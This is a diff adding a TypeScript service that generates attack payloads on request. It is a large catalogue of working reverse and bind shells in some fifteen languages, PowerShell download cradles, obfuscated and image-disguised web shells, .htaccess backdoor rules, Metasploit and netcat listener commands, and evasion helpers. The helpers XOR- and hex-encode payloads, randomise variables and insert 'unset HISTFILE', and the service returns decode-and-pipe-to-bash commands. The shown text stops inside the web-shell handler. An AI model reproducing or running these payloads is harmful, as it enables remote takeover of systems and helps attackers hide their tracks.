@@ -1,0 +1,843 @@
+     1→/**
+     2→ * Payload Generator Service
+     3→ * Comprehensive Reverse Shell & Payload Generator
+     4→ * Port: 3064
+     5→ */
+     6→
+     7→import { serve } from "bun";
+     8→
+     9→// ============================================================================
+    10→// Types & Interfaces
+    11→// ============================================================================
+    12→
+    13→interface PayloadRequest {
+    14→  type: string;
+    15→  ip?: string;
+    16→  port?: number | string;
+    17→  encode?: string;
+    18→  xorKey?: string;
+    19→  shell?: string;
+    20→  listenerIp?: string;
+    21→  listenerPort?: number | string;
+    22→  payload?: string;
+    23→  encoding?: string;
+    24→  os?: string;
+    25→  method?: string;
+    26→  filename?: string;
+    27→  password?: string;
+    28→}
+    29→
+    30→interface WebShellRequest {
+    31→  language: string;
+    32→  password?: string;
+    33→  obfuscate?: boolean;
+    34→  method?: string;
+    35→  filename?: string;
+    36→}
+    37→
+    38→interface BindShellRequest {
+    39→  type: string;
+    40→  port: number | string;
+    41→  encode?: string;
+    42→  shell?: string;
+    43→}
+    44→
+    45→interface ListenerRequest {
+    46→  type: string;
+    47→  ip?: string;
+    48→  port: number | string;
+    49→  ssl?: boolean;
+    50→  key?: string;
+    51→}
+    52→
+    53→// ============================================================================
+    54→// Reverse Shell Payloads Database
+    55→// ============================================================================
+    56→
+    57→const reverseShellPayloads: Record<string, (ip: string, port: string | number, shell?: string) => string[]> = {
+    58→  // Bash
+    59→  bash: (ip, port) => [
+    60→    `bash -i >& /dev/tcp/${ip}/${port} 0>&1`,
+    61→    `bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1'`,
+    62→    `0<&196;exec 196<>/dev/tcp/${ip}/${port}; sh <&196 >&196 2>&196`,
+    63→    `/bin/bash -i > /dev/tcp/${ip}/${port} 0<&1 2>&1`,
+    64→    `exec 5<>/dev/tcp/${ip}/${port};cat <&5 | while read line; do $line 2>&5 >&5; done`,
+    65→    `bash -i 5<> /dev/tcp/${ip}/${port} 0<&5 1>&5 2>&5`,
+    66→  ],
+    67→
+    68→  // Python
+    69→  python: (ip, port) => [
+    70→    `python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("${ip}",${port}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'`,
+    71→    `python -c 'import socket,subprocess,os;s=socket.socket();s.connect(("${ip}",${port}));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"]);s.close()'`,
+    72→    `python3 -c 'import socket,pty,os;s=socket.socket();s.connect(("${ip}",${port}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/sh")'`,
+    73→    `export RHOST="${ip}";export RPORT=${port};python -c 'import sys,socket,os,pty;s=socket.socket();s.connect((os.environ["RHOST"],int(os.environ["RPORT"])));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("/bin/sh")'`,
+    74→    `python3 -c "exec(\\"import socket, subprocess, os; s = socket.socket(); s.connect(('${ip}', ${port})); [os.dup2(s.fileno(), x) for x in range(3)]; subprocess.call(['/bin/sh', '-i'])\\")"`,
+    75→  ],
+    76→
+    77→  // Perl
+    78→  perl: (ip, port) => [
+    79→    `perl -e 'use Socket;$i="${ip}";$p=${port};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'`,
+    80→    `perl -MIO -e '$p=fork;exit,if($p);$c=new IO::Socket::INET(PeerAddr,"${ip}:${port}");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;'`,
+    81→    `perl -e 'use Socket;$i="${ip}";$p=${port};socket(S,2,1,6);connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/*") or die;"cannot exec: $!"'`,
+    82→    `perl -MIO -e '$c=new IO::Socket::INET(PeerAddr,"${ip}:${port}");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;'`,
+    83→  ],
+    84→
+    85→  // PHP
+    86→  php: (ip, port) => [
+    87→    `php -r '$sock=fsockopen("${ip}",${port});exec("/bin/sh -i <&3 >&3 2>&3");'`,
+    88→    `php -r '$s=fsockopen("${ip}",${port});shell_exec("/bin/sh -i <&3 >&3 2>&3");'`,
+    89→    `php -r '$s=fsockopen("${ip}",${port});system("/bin/sh -i <&3 >&3 2>&3");'`,
+    90→    `php -r '$s=fsockopen("${ip}",${port});passthru("/bin/sh -i <&3 >&3 2>&3");'`,
+    91→    `php -r '$s=fsockopen("${ip}",${port});popen("/bin/sh -i <&3 >&3 2>&3", "r");'`,
+    92→    `php -r '$proc=proc_open("/bin/sh",array(0=>array("pipe","r"),1=>array("pipe","w"),2=>array("pipe","w")),$pipes);stream_socket_client("tcp://${ip}:${port}");foreach($pipes as $pipe){$proc&&fclose($pipe);}'`,
+    93→  ],
+    94→
+    95→  // Ruby
+    96→  ruby: (ip, port) => [
+    97→    `ruby -rsocket -e'f=TCPSocket.open("${ip}",${port}).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'`,
+    98→    `ruby -rsocket -e'exit if fork;c=TCPSocket.new("${ip}",${port});while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read}end'`,
+    99→    `ruby -rsocket -e's=TCPSocket.new("${ip}",${port});exec "/bin/sh -i"<s>s 2>s'`,
+   100→    `ruby -rsocket-e 'c=TCPSocket.new("${ip}","${port}");while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read}end'`,
+   101→  ],
+   102→
+   103→  // Netcat
+   104→  netcat: (ip, port) => [
+   105→    `nc -e /bin/sh ${ip} ${port}`,
+   106→    `nc -e /bin/bash ${ip} ${port}`,
+   107→    `nc -c ${ip} ${port}`,
+   108→    `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ${ip} ${port} >/tmp/f`,
+   109→    `rm f;mkfifo f;cat f|/bin/sh -i 2>&1|nc ${ip} ${port} > f`,
+   110→    `rm -f x;mknod x p && nc ${ip} ${port} 0<x | /bin/sh 1>x`,
+   111→    `nc ${ip} ${port} -e /bin/sh`,
+   112→    `/bin/busybox nc ${ip} ${port} -e /bin/sh`,
+   113→    `ncat ${ip} ${port} -e /bin/bash`,
+   114→    `ncat --ssl ${ip} ${port} -e /bin/bash`,
+   115→  ],
+   116→
+   117→  // PowerShell
+   118→  powershell: (ip, port) => {
+   119→    const basePayload = `$client = New-Object System.Net.Sockets.TCPClient('${ip}',${port});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()`;
+   120→    return [
+   121→      `powershell -nop -c "${basePayload}"`,
+   122→      `powershell -NoP -NonI -W Hidden -Exec Bypass -Command "${basePayload}"`,
+   123→      `powershell -windowstyle hidden -e ${Buffer.from(basePayload).toString('base64')}`,
+   124→      `echo ${Buffer.from(basePayload).toString('base64')} | powershell -NoP -NonI -EncodedCommand`,
+   125→      `powershell -c "IEX (New-Object Net.WebClient).DownloadString('http://${ip}/shell.ps1')"`,
+   126→    ];
+   127→  },
+   128→
+   129→  // Java
+   130→  java: (ip, port) => [
+   131→    `java -c 'Runtime r = Runtime.getRuntime();Process p = r.exec(new String[]{"/bin/sh","-i","-c","exec 5<>/dev/tcp/${ip}/${port};cat <&5 | while read line; do \\$line 2>&5 >&5; done"});p.waitFor();'`,
+   132→    `r = Runtime.getRuntime(); p = new String[]{"/bin/bash","-c","exec 5<>/dev/tcp/${ip}/${port};cat <&5 | while read line; do \$line 2>&5 >&5; done"}; r.exec(p);`,
+   133→    `public class Rev { public static void main(String[] args) throws Exception { Process p=new ProcessBuilder("/bin/bash").redirectErrorStream(true).start();Socket s=new Socket("${ip}",${port});InputStream pi=p.getInputStream(),si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);}p.destroy();}}`,
+   134→  ],
+   135→
+   136→  // Telnet
+   137→  telnet: (ip, port) => [
+   138→    `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|telnet ${ip} ${port} > /tmp/f`,
+   139→    `telnet ${ip} ${port} | /bin/bash | telnet ${ip} $((${port}+1))`,
+   140→    `TF=$(mktemp);tail -f $TF | /bin/sh -i 2>&1 | telnet ${ip} ${port} > $TF`,
+   141→    `rm f;mkfifo f;sh -i <f 2>&1 | telnet ${ip} ${port} > f`,
+   142→    `telnet ${ip} ${port} | /bin/sh | telnet ${ip} 4445`,
+   143→  ],
+   144→
+   145→  // Socat
+   146→  socat: (ip, port) => [
+   147→    `socat TCP:${ip}:${port} EXEC:"bash -li",pty,stderr,setsid,sigint,sane`,
+   148→    `socat TCP:${ip}:${port} EXEC:'bash -li',pty,stderr,setsid,sigint,sane`,
+   149→    `socat tcp-connect:${ip}:${port} exec:/bin/sh,pty,stderr,setsid,sigint,sane`,
+   150→    `socat OPEN:/dev/tty,raw,echo=0 TCP:${ip}:${port}`,
+   151→    'socat FILE:`tty`,raw,echo=0 TCP:' + ip + ':' + port.toString(),
+   152→    `socat -d -d TCP:${ip}:${port} EXEC:sh,pty,stderr,setsid,sigint,sane`,
+   153→  ],
+   154→
+   155→  // Awk/Gawk
+   156→  awk: (ip, port) => [
+   157→    `awk 'BEGIN{s="/inet/tcp/0/'${ip}'/'${port}'";do{printf "shell> "|& s;s|& getline c;if(c){while((c |& getline)>0)print $0 |& c;close(c)}}while(c!="exit")}' /dev/null`,
+   158→    `gawk 'BEGIN {Port = ${port}; IP = "${ip}"; s = "/inet/tcp/0/" IP "/" Port; while (1) { do { printf "> " |& s; s |& getline cmd; if (cmd) { while ((cmd |& getline line) > 0) print line |& s; close(cmd); } } while (cmd != "exit"); close(s); }}'`,
+   159→    `awk 'BEGIN{s="/inet/tcp/0/'${ip}'/'${port}'";for(;;){s|&getline c;if(c){while((c|&getline)>0)print|&c;close(c)}}}'`,
+   160→  ],
+   161→
+   162→  // Zsh
+   163→  zsh: (ip, port) => [
+   164→    `zsh -i >& /dev/tcp/${ip}/${port} 0>&1`,
+   165→    `zmodload zsh/net/tcp && ztcp ${ip} ${port} && zsh >& $REPLY 2>&1 & REPLY=$?`,
+   166→    `zsh -c 'zmodload zsh/net/tcp && xztcp ${ip} ${port} && zsh >& $REPLY 2>&1 0>&1'`,
+   167→    `zsh -c 'exec 3<>/dev/tcp/${ip}/${port};zsh <&3 >&3 2>&3'`,
+   168→  ],
+   169→
+   170→  // Node.js
+   171→  nodejs: (ip, port) => [
+   172→    `node -e 'const net=require("net"),cp=require("child_process"),sh=cp.spawn("/bin/sh");const client=new net.Socket();client.connect(${port},"${ip}",()=>{client.pipe(sh.stdin);sh.stdout.pipe(client);sh.stderr.pipe(client)});'`,
+   173→    `node -e '(function(){var require global.require||global.process.mainModule.constructor._load;var net=require("net"),spawn=require("child_process").spawn;var c=net.createConnection(${port},"${ip}",function(){var sh=spawn("/bin/sh",[]);c.pipe(sh.stdin);sh.stdout.pipe(c);sh.stderr.pipe(c)})})()'`,
+   174→    `node -e 'var net = require("net"), cp = require("child_process"), sh = cp.spawn("/bin/sh", []); var s = new net.Socket(); s.connect(${port}, "${ip}", function () { s.pipe(sh.stdin); sh.stdout.pipe(s); sh.stderr.pipe(s); });'`,
+   175→    `require("child_process").exec("bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1'")`,
+   176→  ],
+   177→
+   178→  // Lua
+   179→  lua: (ip, port) => [
+   180→    `lua -e 'local s=require("socket");local t=s.tcp();t:connect("${ip}",${port});while true do local r=t:receive();local f=io.popen(r,"r");local o=f:read("*a");f:close();t:send(o);end'`,
+   181→    `lua -e 'local socket=require("socket");local server=socket.tcp();server:connect("${ip}",${port});while true do local line=server:receive();local handle=io.popen(line,"r");local output=handle:read("*a");handle:close();server:send(output);end'`,
+   182→    `lua5.1 -e 'local s=socket.tcp() s:connect("${ip}",${port}) while true do local r,l=s:receive() if r==nil then break end local f=io.popen(l,"r") local o=f:read("*a") f:close() s:send(o) end'`,
+   183→  ],
+   184→
+   185→  // C Source Code
+   186→  c: (ip, port) => [
+   187→    `#include <stdio.h>
+   188→#include <sys/socket.h>
+   189→#include <sys/types.h>
+   190→#include <stdlib.h>
+   191→#include <unistd.h>
+   192→#include <netinet/in.h>
+   193→#include <arpa/inet.h>
+   194→
+   195→int main(int argc, char *argv[]) {
+   196→    struct sockaddr_in sa;
+   197→    int s;
+   198→
+   199→    sa.sin_family = AF_INET;
+   200→    sa.sin_addr.s_addr = inet_addr("${ip}");
+   201→    sa.sin_port = htons(${port});
+   202→
+   203→    s = socket(AF_INET, SOCK_STREAM, 0);
+   204→    connect(s, (struct sockaddr *)&sa, sizeof(sa));
+   205→    dup2(s, 0);
+   206→    dup2(s, 1);
+   207→    dup2(s, 2);
+   208→
+   209→    execve("/bin/sh", 0, 0);
+   210→    return 0;
+   211→}`,
+   212→    `#include <stdio.h>
+   213→#include <sys/socket.h>
+   214→#include <unistd.h>
+   215→#include <netinet/in.h>
+   216→#include <arpa/inet.h>
+   217→
+   218→int main(void) {
+   219→    int sockfd;
+   220→    struct sockaddr_in srv_addr;
+   221→    
+   222→    sockfd = socket(AF_INET, SOCK_STREAM, 0);
+   223→    srv_addr.sin_family = AF_INET;
+   224→    srv_addr.sin_port = htons(${port});
+   225→    srv_addr.sin_addr.s_addr = inet_addr("${ip}");
+   226→    
+   227→    connect(sockfd, (struct sockaddr *)&srv_addr, sizeof(srv_addr));
+   228→    dup2(sockfd, 0);
+   229→    dup2(sockfd, 1);
+   230→    dup2(sockfd, 2);
+   231→    
+   232→    char *argv[] = {"/bin/sh", NULL};
+   233→    execve("/bin/sh", argv, NULL);
+   234→    return 0;
+   235→}`,
+   236→  ],
+   237→};
+   238→
+   239→// ============================================================================
+   240→// Bind Shell Payloads
+   241→// ============================================================================
+   242→
+   243→const bindShellPayloads: Record<string, (port: string | number, shell?: string) => string[]> = {
+   244→  bash: (port) => [
+   245→    `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc -lvp ${port} >/tmp/f`,
+   246→    `while true; do nc -lvp ${port} -e /bin/sh; done`,
+   247→    `bash -c 'bash -i >& /dev/tcp/0.0.0.0/${port} 0>&1'`,
+   248→  ],
+   249→  
+   250→  python: (port) => [
+   251→    `python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("0.0.0.0",${port}));s.listen(1);c,a=s.accept();os.dup2(c.fileno(),0);os.dup2(c.fileno(),1);os.dup2(c.fileno(),2);subprocess.call(["/bin/sh","-i"])'`,
+   252→    `python -c 'import socket,subprocess;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("0.0.0.0",${port}));s.listen(1);c,_=s.accept();[os.dup2(c.fileno(),x) for x in (0,1,2)];subprocess.call(["/bin/sh","-i"])'`,
+   253→  ],
+   254→  
+   255→  perl: (port) => [
+   256→    `perl -e 'use Socket;$p=${port};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));setsockopt(S,SOL_SOCKET,SO_REUSEADDR,1);bind(S,sockaddr_in($p,INADDR_ANY));listen(S,1);accept(C,S);open(STDIN,">&C");open(STDOUT,">&C");open(STDERR,">&C");exec("/bin/sh -i");'`,
+   257→  ],
+   258→  
+   259→  php: (port) => [
+   260→    `php -r '$s=socket_create(AF_INET,SOCK_STREAM,SOL_TCP);socket_bind($s,"0.0.0.0",${port});socket_listen($s,1);$c=socket_accept($s);for($i=0;$i<=2;$i++)dup2($c,$i);exec("/bin/sh -i");'`,
+   261→  ],
+   262→  
+   263→  ruby: (port) => [
+   264→    `ruby -rsocket -e 's=TCPServer.new("0.0.0.0",${port});c=s.accept;IO.popen("/bin/sh","r+"){|io|c.print(io.read)while !c.eof?}'`,
+   265→    `ruby -rsocket -e 'f=TCPServer.new("0.0.0.0",${port}).accept;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'`,
+   266→  ],
+   267→  
+   268→  netcat: (port) => [
+   269→    `nc -lvp ${port} -e /bin/sh`,
+   270→    `nc -lnvp ${port} -e /bin/bash`,
+   271→    `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc -lvnp ${port} >/tmp/f`,
+   272→    `ncat -lvp ${port} -e /bin/sh`,
+   273→  ],
+   274→  
+   275→  socat: (port) => [
+   276→    `socat TCP-LISTEN:${port},reuseaddr EXEC:"bash -li",pty,stderr,setsid,sigint,sane`,
+   277→    `socat TCP-LISTEN:${port},fork EXEC:/bin/sh`,
+   278→  ],
+   279→  
+   280→  nodejs: (port) => [
+   281→    `node -e 'const net=require("net"),cp=require("child_process");net.createServer(s=>{const sh=cp.spawn("/bin/sh");s.pipe(sh.stdin);sh.stdout.pipe(s);sh.stderr.pipe(s)}).listen(${port},"0.0.0.0")'`,
+   282→  ],
+   283→};
+   284→
+   285→// ============================================================================
+   286→// Web Shell Payloads
+   287→// ============================================================================
+   288→
+   289→const webShellPayloads: Record<string, (password?: string) => string[]> = {
+   290→  php_simple: (password = "cmd") => [`<?php if(isset($_POST['${password}'])){echo '<pre>';system($_POST['${password}']);echo '</pre>';}?>`],
+   291→  
+   292→  php_obfuscated: (password = "cmd") => [
+   293→    `<?php @eval($_POST['${password}']);?>`,
+   294→    `<?php $_='${password}';@$$_($_REQUEST[$_]);?>`,
+   295→    `<?php $a='sys'.'tem';@$_POST['${password}']?$a($_POST['${password}']):'';?>`,
+   296→    `<?php function a($b){return $b;}a($_POST['${password}'])&&system($_POST['${password}']);?>`,
+   297→    `<?php @$_++;$__=("_"^"?").("%"^"@").("!"^"{").("~"^"]");$___=("$__");@$___($_POST['${password}']);?>`,
+   298→  ],
+   299→  
+   300→  php_image: (password = "cmd") => [
+   301→    `\xff\xd8\xff\xe0<?php if(isset($_POST['${password}'])){system($_POST['${password}']);}?>\xff\xd9`,
+   302→    `GIF89a<?php if(isset($_POST['${password}'])){system($_POST['${password}']);}?>`,
+   303→    `<html><body><?php if(isset($_POST['${password}'])){system($_POST['${password}']);}?></body></html>`,
+   304→  ],
+   305→  
+   306→  asp: (password = "cmd") => [
+   307→    `<%@ Language=VBScript %><%If Request("${password}")<>"" Then ExecuteGlobal Request("${password}")%>`,
+   308→    `<%eval request("${password}")%>`,
+   309→    `<%execute request("${password}")%>`,
+   310→    `<%Set o = Server.CreateObject("wscript.shell"):o.run cmd.exe /c "&request("${password}")&"", 0 %>`
+   311→  ],
+   312→  
+   313→  aspx: (password = "cmd") => [
+   314→    `<%@ Page Language="Jscript"%><%eval(Request.Item["${password}"],"unsafe");%>`,
+   315→    `<%@ Import Namespace="System.Reflection" %><%@ Import Namespace="System.Runtime.CompilerServices" %><%@ Page Language="C#" %><%Response.Write(new AssemblyLoad().GetType("System.Diagnostics.Process").GetMethods()[91].Invoke(null,new object[]{"cmd.exe /c "+Request["${password}"]}));%>`,
+   316→  ],
+   317→  
+   318→  jsp: (password = "cmd") => [
+   319→    `<%Runtime.getRuntime().exec(request.getParameter("${password}"));%>`,
+   320→    `<%@ page import="java.util.*,java.io.*"%><HTML><BODY><FORM METHOD="GET" NAME="myform" ACTION=""><INPUT TYPE="text" NAME="cmd"><INPUT TYPE="submit" VALUE="Send"></FORM><pre><%if(request.getParameter("cmd")!=null){out.println("Command: " + request.getParameter("cmd") + "<BR>");Process p = Runtime.getRuntime().exec(request.getParameter("cmd"));OutputStream os = p.getInputStream();InputStream in = p.getInputStream();DataInputStream dis = new DataInputStream(in);String disr = dis.readLine();while(disr!=null){out.println(disr);disr = dis.readLine();}}%></pre></BODY></HTML>`,
+   321→  ],
+   322→  
+   323→  cgi: (password = "cmd") => [
+   324→    `#!/bin/bash\necho Content-type: text/html\necho ""\neval \$(echo \${QUERY_STRING}|tr '&' ';')\nif [ "\$${password}" ]; then echo "<pre>";\$${password}; echo "</pre>"; fi`,
+   325→  ],
+   326→  
+   327→  htaccess: () => [
+   328→    `AddType application/x-httpd-php .jpg\nAddHandler application/x-httpd-php .jpg\nOptions +FollowSymLinks +MultiViews\nDirectoryIndex index.jpg`,
+   329→    `Options +ExecCGI\nAddHandler cgi-script .gif\nRewriteEngine on\nRewriteRule ^.*\\.gif\$ /backdoor.gif [NC,L]`,
+   330→  ],
+   331→};
+   332→
+   333→// ============================================================================
+   334→// Listener Commands
+   335→// ============================================================================
+   336→
+   337→const listenerCommands: Record<string, (ip: string, port: string | number, options?: Partial<ListenerRequest>) => string[]> = {
+   338→  netcat: (ip, port) => [
+   339→    `nc -lvnp ${port}`,
+   340→    `nc -vlp ${port}`,
+   341→    `nc -lk ${port}`,
+   342→  ],
+   343→  
+   344→  ncat: (ip, port, options) => {
+   345→    const cmds = [`ncat -lvnp ${port}`];
+   346→    if (options?.ssl) {
+   347→      cmds.push(`ncat --ssl -lvnp ${port}`);
+   348→      cmds.push(`ncat --ssl --ssl-cert cert.pem --ssl-key key.pem -lvnp ${port}`);
+   349→    }
+   350→    return cmds;
+   351→  },
+   352→  
+   353→  rlwrap: (ip, port) => [
+   354→    `rlwrap nc -lvnp ${port}`,
+   355→    `rlwrap -a nc -lvnp ${port}`,
+   356→  ],
+   357→  
+   358→  socat: (ip, port, options) => {
+   359→    const cmds = [
+   360→      `socat FILE:\`tty\`,raw,echo=0 TCP-LISTEN:${port}`,
+   361→      `socat TCP-LISTEN:${port},reuseaddr STDOUT`
+   362→    ];
+   363→    if (options?.ssl) {
+   364→      cmds.push(`socat OPENSSL-LISTEN:${port},cert=cert.pem,key=key.pem,verify=0,fork STDOUT`);
+   365→    }
+   366→    return cmds;
+   367→  },
+   368→  
+   369→  python: (ip, port) => [
+   370→    `python3 -c 'import socket,os;s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1);s.bind(("0.0.0.0",${port}));s.listen(1);c,a=s.accept();os.dup2(c.fileno(),0);os.dup2(c.fileno(),1);os.dup2(c.fileno(),2);import pty;pty.spawn("/bin/bash")'`,
+   371→    `python -m http.server ${port}`,
+   372→  ],
+   373→  
+   374→  pwncat: (ip, port) => [
+   375→    `pwncat -lp ${port}`,
+   376→    `pwncat -lp ${port} --method python`,
+   377→  ],
+   378→  
+   379→  msfvenom: (ip, port) => [
+   380→    `msfconsole -q -x "use exploit/multi/handler; set PAYLOAD generic/shell_reverse_tcp; set LHOST ${ip}; set LPORT ${port}; run"`,
+   381→    `msfconsole -q -x "use exploit/multi/handler; set PAYLOAD linux/x86/meterpreter/reverse_tcp; set LHOST ${ip}; set LPORT ${port}; run"`,
+   382→    `msfconsole -q -x "use exploit/multi/handler; set PAYLOAD windows/meterpreter/reverse_tcp; set LHOST ${ip}; set LPORT ${port}; run"`,
+   383→    `msfconsole -q -x "use exploit/multi/handler; set PAYLOAD cmd/unix/reverse_bash; set LHOST ${ip}; set LPORT ${port}; run"`,
+   384→  ],
+   385→  
+   386→  powercat: (ip, port) => [
+   387→    `powercat -l -p ${port}`,
+   388→    `powercat -l -p ${port} -e cmd.exe`,
+   389→    `powercat -l -p ${port} -k -v`,
+   390→  ],
+   391→};
+   392→
+   393→// ============================================================================
+   394→// Obfuscation Functions
+   395→// ============================================================================
+   396→
+   397→function toBase64(input: string): string {
+   398→  return Buffer.from(input).toString('base64');
+   399→}
+   400→
+   401→function fromBase64(input: string): string {
+   402→  try {
+   403→    return Buffer.from(input, 'base64').toString('utf-8');
+   404→  } catch {
+   405→    return input;
+   406→  }
+   407→}
+   408→
+   409→function xorEncrypt(input: string, key: string = "KEY"): string {
+   410→  let result = '';
+   411→  for (let i = 0; i < input.length; i++) {
+   412→    result += String.fromCharCode(
+   413→      input.charCodeAt(i) ^ key.charCodeAt(i % key.length)
+   414→    );
+   415→  }
+   416→  return result;
+   417→}
+   418→
+   419→function toHex(input: string): string {
+   420→  let hex = '';
+   421→  for (let i = 0; i < input.length; i++) {
+   422→    const h = input.charCodeAt(i).toString(16);
+   423→    hex += '\\x' + (h.length === 2 ? h : '0' + h);
+   424→  }
+   425→  return hex;
+   426→}
+   427→
+   428→function urlEncode(input: string): string {
+   429→  return encodeURIComponent(input);
+   430→}
+   431→
+   432→function generateRandomVarName(length: number = 8): string {
+   433→  const chars = 'abcdefghijklmnopqrstuvwxyz';
+   434→  let name = chars[Math.floor(Math.random() * chars.length)];
+   435→  for (let i = 1; i < length; i++) {
+   436→    name += chars[Math.floor(Math.random() * chars.length)] + Math.floor(Math.random() * 10);
+   437→  }
+   438→  return name;
+   439→}
+   440→
+   441→function randomizeVariables(payload: string): string {
+   442→  const varPattern = /\$([a-zA-Z_][a-zA-Z0-9_]*)/g;
+   443→  const replacements = new Map<string, string>();
+   444→  
+   445→  return payload.replace(varPattern, (match, varName) => {
+   446→    if (!replacements.has(varName)) {
+   447→      replacements.set(varName, generateRandomVarName());
+   448→    }
+   449→    return '$' + replacements.get(varName)!;
+   450→  });
+   451→}
+   452→
+   453→function insertDeadCode(payload: string): string {
+   454→  const deadCodeSnippets = [
+   455→    '_=$((RANDOM))',
+   456→    'unset HISTFILE',
+   457→    'export PATH=/usr/bin:$PATH',
+   458→    'true',
+   459→    ':',
+   460→    '[ ]',
+   461→    '((1))',
+   462→  ];
+   463→  
+   464→  const lines = payload.split(';');
+   465→  const result: string[] = [];
+   466→  
+   467→  for (const line of lines) {
+   468→    result.push(line);
+   469→    if (Math.random() > 0.6) {
+   470→      result.push(deadCodeSnippets[Math.floor(Math.random() * deadCodeSnippets.length)]);
+   471→    }
+   472→  }
+   473→  
+   474→  return result.join(';');
+   475→}
+   476→
+   477→function splitString(payload: string): string {
+   478→  // Split into chunks and concatenate
+   479→  const chunkSize = Math.ceil(payload.length / 4);
+   480→  const chunks: string[] = [];
+   481→  
+   482→  for (let i = 0; i < payload.length; i += chunkSize) {
+   483→    chunks.push(`"${payload.slice(i, i + chunkSize)}"`);
+   484→  }
+   485→  
+   486→  return chunks.join('.');
+   487→}
+   488→
+   489→// ============================================================================
+   490→// Encoding/Obfuscation Application
+   491→// ============================================================================
+   492→
+   493→function applyEncoding(payload: string, encoding: string, xorKey?: string): string {
+   494→  switch (encoding.toLowerCase()) {
+   495→    case 'base64':
+   496→      return toBase64(payload);
+   497→      
+   498→    case 'xor':
+   499→      if (!xorKey) xorKey = 'SECRET';
+   500→      const encrypted = xorEncrypt(payload, xorKey);
+   501→      return toHex(encrypted);
+   502→      
+   503→    case 'url':
+   504→      return urlEncode(payload);
+   505→      
+   506→    case 'hex':
+   507→      return toHex(payload);
+   508→      
+   509→    case 'randomize':
+   510→      return randomizeVariables(payload);
+   511→      
+   512→    case 'deadcode':
+   513→      return insertDeadCode(payload);
+   514→      
+   515→    case 'split':
+   516→      return splitString(payload);
+   517→      
+   518→    default:
+   519→      return payload;
+   520→  }
+   521→}
+   522→
+   523→function getDecodedCommand(encodedPayload: string, encoding: string, xorKey?: string): string {
+   524→  switch (encoding.toLowerCase()) {
+   525→    case 'base64':
+   526→      return `echo '${encodedPayload}' | base64 -d | bash`;
+   527→      
+   528→    case 'xor': {
+   529→      if (!xorKey) xorKey = 'SECRET';
+   530→      return `# XOR decode with key '${xorKey}'\n# Use: python3 -c "import sys; print(''.join(chr(ord(c)^ord('${xorKey}'[i%len('${xorKey}')])) for i,c in enumerate(bytes.fromhex('${encodedPayload}'.replace('\\\\x','')))))" | bash`;
+   531→    }
+   532→      
+   533→    case 'url':
+   534→      return `echo '${encodedPayload}' | python3 -c "import sys,urllib.parse;print(urllib.parse.unquote(sys.stdin.read()))" | bash`;
+   535→      
+   536→    case 'hex':
+   537→      return `echo -e '${encodedPayload}' | bash`;
+   538→      
+   539→    default:
+   540→      return encodedPayload;
+   541→  }
+   542→}
+   543→
+   544→// ============================================================================
+   545→// API Handlers
+   546→// ============================================================================
+   547→
+   548→async function handleGenerateReverseShell(req: Request): Promise<Response> {
+   549→  try {
+   550→    const body = await req.json() as PayloadRequest;
+   551→    const { type = 'bash', ip = '127.0.0.1', port = 4444, encode, xorKey, shell } = body;
+   552→
+   553→    if (!ip || !port) {
+   554→      return jsonResponse({ error: 'IP and port are required' }, 400);
+   555→    }
+   556→
+   557→    const generator = reverseShellPayloads[type.toLowerCase()];
+   558→    if (!generator) {
+   559→      return jsonResponse({ error: `Unknown reverse shell type: ${type}`, availableTypes: Object.keys(reverseShellPayloads) }, 400);
+   560→    }
+   561→
+   562→    let payloads = generator(ip.toString(), port.toString(), shell);
+   563→    
+   564→    if (encode) {
+   565→      payloads = payloads.map(p => applyEncoding(p, encode, xorKey));
+   566→    }
+   567→
+   568→    return jsonResponse({
+   569→      type,
+   570→      ip,
+   571→      port,
+   572→      encoding: encode || 'none',
+   573→      payloads,
+   574→      decodedCommand: encode ? getDecodedCommand(payloads[0], encode, xorKey) : undefined,
+   575→    });
+   576→  } catch (error) {
+   577→    return jsonResponse({ error: 'Invalid request body' }, 400);
+   578→  }
+   579→}
+   580→
+   581→async function handleGenerateWebShell(req: Request): Promise<Response> {
